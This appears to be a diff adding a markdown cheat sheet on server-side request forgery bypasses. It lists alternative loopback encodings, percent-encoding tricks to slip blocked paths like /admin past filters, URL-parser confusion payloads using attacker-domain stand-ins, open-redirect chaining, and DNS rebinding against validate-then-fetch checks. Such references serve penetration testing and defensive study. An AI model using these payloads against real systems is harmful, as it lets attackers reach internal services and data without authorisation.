@@ -1,0 +1,42 @@
+# SSRF — Filter & Allowlist Bypass
+
+The bypass class depends on *what* the filter inspects: a literal-string blocklist, a domain allowlist parsed by a permissive URL parser, or a resolved-IP check performed before the fetch.
+
+## Filter bypass for `localhost`/`127.0.0.1` blocks
+
+```
+Decimal:       2130706433
+Octal:         017700000001
+Shortened:     127.1
+Alt loopback:  127.0.0.2   (still resolves to localhost on most systems)
+IPv6 loopback: [::1]   [0:0:0:0:0:ffff:127.0.0.1]   (IPv4-mapped IPv6)
+Public DNS you control, A record → 127.0.0.1
+```
+
+A blocked word in the path (`/admin`): change its case, or percent-encode one letter so that the filter still reads the
+code and the internal server decodes it: `/%61dmin` in a JSON body, `/%2561dmin` in a form body or query string, which
+the application decodes once before the filter. Still refused: one more `25`, for a filter that decodes before it looks.
+
+## Filter bypass for domain-allowlist filters with a broken URL parser
+
+```
+Userinfo confusion:     https://expected-domain@attacker-domain
+URL fragment:           https://attacker-domain#expected-domain
+Open-redirect chaining: ?page=https://trusted-domain/redirect?to=http://internal-target
+CIDR notation:          http://127.0.0.1/16
+Encoded IP, per-octet:  http://0x7f.0x0.0x0.0x1/   http://0177.0.0.1/
+TLD confusion:          http://attacker-domain.localhost
+JAR scheme:             jar:http://attacker-domain!/
+URL encoding / fuzzing combinations of the above
+```
+Encoded `#` in the userinfo: `http://localhost:80%2523@expected-domain/` in a form body or query string (`%23` in JSON).
+It works where the validator reads `expected-domain` as the host and the fetcher decodes once more, to `#`, and goes to
+`localhost`.
+
+Open-redirect chaining works because the filter inspects only the *trusted* host; CIDR/per-octet forms and the JAR unwrap rely on the fetcher resolving more permissively than the validator parses. PHP `filter_var($url, FILTER_VALIDATE_URL)` validates *shape*, not reachability.
+
+## DNS rebinding — defeating validate-then-fetch
+
+Where the filter validates a hostname's *resolved IP* at request time but a separate component fetches moments later, register a domain with a very low TTL resolving to an allowed IP on the validation lookup and to an internal IP on the fetch (or chain a CNAME through both). Confirm the target's actual re-resolution window.
+
+Redirect-following and per-hop revalidation, the redirect-loop technique, rebinding tooling and further loopback spellings: `redirect-revalidation.md`.
